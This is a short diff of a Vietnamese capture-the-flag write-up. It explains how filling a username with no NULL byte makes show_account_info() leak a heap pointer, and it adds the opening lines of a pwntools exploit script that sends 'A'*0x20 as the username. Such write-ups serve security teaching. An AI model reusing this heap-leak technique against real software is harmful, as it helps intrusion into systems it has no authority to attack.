@@ -69,6 +69,7 @@ Trong hàm `show_account_info()` thì có một số thành phần được in r
 
 Nếu tạo 1 tài khoản nhập full BYTE không có NULL rồi dùng `show_account_info()` thì có thể nối chuỗi leak Heap ở con trỏ `*next` .
 
+Script:
 ```py
 p.sendlineafter(b'choice:',b'1')    //Tạo tài khoản
 p.sendafter(b'username:',b'A'*0x20)
